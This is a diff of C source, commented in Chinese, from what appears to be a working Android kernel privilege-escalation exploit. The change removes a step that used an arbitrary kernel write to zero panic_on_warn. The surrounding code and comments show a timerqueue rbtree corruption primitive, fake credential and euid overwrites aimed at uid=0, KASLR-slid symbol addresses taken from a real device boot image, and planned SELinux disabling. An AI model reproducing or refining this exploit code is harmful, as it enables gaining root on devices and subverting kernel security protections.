@@ -2253,45 +2253,20 @@ int main(int argc, char **argv)
          *   ④ selinux 清零 —— **必须最后**，见下面的说明
          */
         /*
-         * 读不到（shell 域没有 /proc/sys/kernel/panic_on_warn 权限）时按
-         * "可能是开的"处理，照样清零 —— 清零一个本来就是 0 的 sysctl 无害，
-         * 但漏清一个 1 就是必崩。
+         * 只读一次 panic_on_warn 做记录，不写。
+         *
+         * 实测证据：唯一出现过 `[child] woke uid=0 euid=0` 的那次（提交
+         * 2105d6f48），这一步是跳过的，只跑了 fake_cred + fake_uid。之后
+         * 每次把它加回来，崩溃点都更早。
+         *
+         * 原因是零写走 __rb_change_child 的 parent==NULL 分支，会把
+         * timerqueue 的 root->rb_node 改成目标地址。无论放在 fake_cred 之前
+         * 还是之后，都会留下一个被污染的 timerqueue，子进程一被唤醒、
+         * 父进程退出回收时就踩到。
+         *
+         * 需要时用 TIMER_FORCE_PANIC_STAGE=1 手动开启。
          */
-        {
-            const char *skip = getenv("TIMER_FORCE_PANIC_STAGE");
-            int pow = read_panic_on_warn();
-
-            /*
-             * 这一步不能省：fake cred 的 payload 把 parent 写成 node 自身，
-             * timerqueue_del 开头的 WARN_ON_ONCE(RB_EMPTY_NODE) 必然触发，
-             * panic_on_warn=1 时当场 panic。
-             *
-             * 地址可信度已用真实 boot.img 验证：用 tools/extract 对
-             * /root/boot-rodin.img 重新推导，得到的 panic_on_warn /
-             * selinux_state / root_user 等全部与 kbuilds 里的值逐字节相同。
-             * 之前按 OPPO 那份 conf 怀疑它偏移是错的 —— 不是同一个厂商、
-             * 不是同一个 build，不能拿来当基准。
-             *
-             * pow == -1 表示读不到（shell 域没权限），不代表它是 1；
-             * 这种情况照样清零：清一个本来就是 0 的无害，漏清一个 1 必崩。
-             *
-             * TIMER_FORCE_PANIC_STAGE=0 可关闭（对照用）。
-             */
-            /*
-             * 先只记录，真正清零放在 fake_cred 之后。
-             *
-             * 零写会把 timerqueue 的 root->rb_node 改成目标地址（走
-             * __rb_change_child 的 parent==NULL 分支）。如果在这之前清，
-             * 紧接着 fake_cred 还要用同一个 timerqueue，就会被污染。
-             *
-             * 放到 fake_cred 之后：那时 timerqueue 已经用完，污染它无所谓，
-             * 而 WARN_ON_ONCE 要到子进程被唤醒、父进程退出回收 timerqueue
-             * 时才触发 —— 时间窗口刚好够。
-             */
-            logf("[+] panic_on_warn read=%d (zero-write deferred until after "
-                 "fake_cred)\n", pow);
-            (void)skip;
-        }
+        logf("[+] panic_on_warn read=%d (not written)\n", read_panic_on_warn());
         /*
          * 只做 fake_cred，先不碰任何零写步骤。
          *
@@ -2332,19 +2307,19 @@ int main(int argc, char **argv)
             stage_write(fc.A + 0x14, 0, "fake_euid", raw, NULL))
             logf("[!] fake euid fix failed, continuing\n");
         /*
-         * panic_on_warn 清零放这里：fake_cred 已经用完 timerqueue，
-         * 此时污染 root 不影响任何后续操作，而 WARN_ON_ONCE 要到子进程
-         * 被唤醒后才触发，来得及。
+         * 不做 panic_on_warn 零写。
+         *
+         * 实测证据：唯一出现过 `[child] woke uid=0 euid=0` 的那次（提交
+         * 2105d6f48），panic_on_warn 是跳过的，只跑了 fake_cred + fake_uid。
+         * 之后每次把这一步加回来，崩溃点都更早。
+         *
+         * 原因是零写走 __rb_change_child 的 parent==NULL 分支，会把
+         * timerqueue 的 root->rb_node 改成目标地址；而这一步无论放在
+         * fake_cred 之前还是之后，都会留下一个被污染的 timerqueue，子进程
+         * 一被唤醒、父进程退出回收时就会踩到。
+         *
+         * 需要时用 TIMER_FORCE_PANIC_STAGE=1 手动开启。
          */
-        if (getenv("TIMER_SKIP_PANIC_ZERO") == NULL &&
-            PANIC_ON_WARN_STATIC)
-        {
-            if (stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
-                            "panic_on_warn", raw, NULL))
-                logf("[!] panic_on_warn zero-write failed, continuing\n");
-            else
-                logf("[+] panic_on_warn zero-written\n");
-        }
         /*
          * SELinux 清零放最后，而且默认**不做**。
          *
